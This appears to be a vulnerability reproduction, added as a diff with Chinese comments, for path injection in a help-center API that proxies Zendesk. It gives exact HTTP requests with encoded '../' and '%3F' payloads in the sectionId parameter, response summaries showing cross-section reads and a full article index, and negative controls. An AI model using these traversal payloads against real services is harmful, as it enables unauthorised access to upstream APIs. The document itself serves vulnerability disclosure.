@@ -1,0 +1,42 @@
+# 上游路径注入复现（实测请求/响应摘要）
+
+# 0) 取真实 sectionId
+GET /api/help/list?noBase=true HTTP/1.1
+Host: <TARGET>
+User-Agent: <UA>
+=> 200 {"code":200,"data":[{"id":8257098693007,"articleList":[...]}, ...]}   # 共 11 个 section
+
+# 1) 基线：证明是 Zendesk sections/<id>/articles.json 的代理
+GET /api/help/article?sectionId=8257098693007&pageNo=1&pageSize=10&noBase=true HTTP/1.1
+Host: <TARGET>
+User-Agent: <UA>
+=> 200 {"code":200,"data":{"count":11,"page":1,"per_page":10,
+     "next_page":"https://<ZENDESK_HOST>/api/v2/help_center/en-us/sections/8257098693007/articles.json?page=2&per_page=10",
+     "articles":[...]}}
+
+# 2) 跨 section 穿越（%2F..%2F）
+GET /api/help/article?sectionId=8257098693007%2F..%2F10328068974095&pageNo=1&pageSize=10&noBase=true HTTP/1.1
+Host: <TARGET>
+User-Agent: <UA>
+=> 200 {"code":200,"data":{"count":18,
+     "next_page":"https://<ZENDESK_HOST>/api/v2/help_center/en-us/sections/10328068974095/articles.json?page=2&per_page=10"}}
+# 判据：响应 md5 与直接请求 sectionId=10328068974095 完全一致（实测 64ccfe44）
+
+# 3) 全站文章索引（%3F 把固定后缀挤进 query）
+GET /api/help/article?sectionId=..%2F..%2Farticles.json%3F&pageNo=1&pageSize=10&noBase=true HTTP/1.1
+Host: <TARGET>
+User-Agent: <UA>
+=> 200 {"code":200,"data":{"count":3034,"page_count":304,
+     "next_page":"https://<ZENDESK_HOST>/api/v2/help_center/en-us/articles.json?page=2&per_page=10",
+     "articles":[{"id":18326651521935,"section_id":8195235142415,...}, ...]}}
+# 两次复测 md5 一致（实测 02b758c8）
+
+# 4) 阴性对照（用来排除「随便什么参数都报错」和更大利用面）
+GET /api/help/article?sectionId=8257098693007%252F..%252F10328068974095&pageNo=1&pageSize=10&noBase=true
+=> {"code":"error","msg":"系统异常，请稍后重试","data":""}     # 不二次解码
+
+GET /api/help/article?sectionId=..%2F..%2Fusers.json%3F&pageNo=1&pageSize=10&noBase=true
+=> {"code":"error","msg":"系统异常，请稍后重试","data":""}     # 上游 401 被隐藏，仅公开 help_center 可读
+
+GET /api/help/article?sectionId=1&pageNo=1&pageSize=10&noBase=true
+=> {"code":"error","msg":"系统异常，请稍后重试","data":""}     # 占位 sectionId 无效
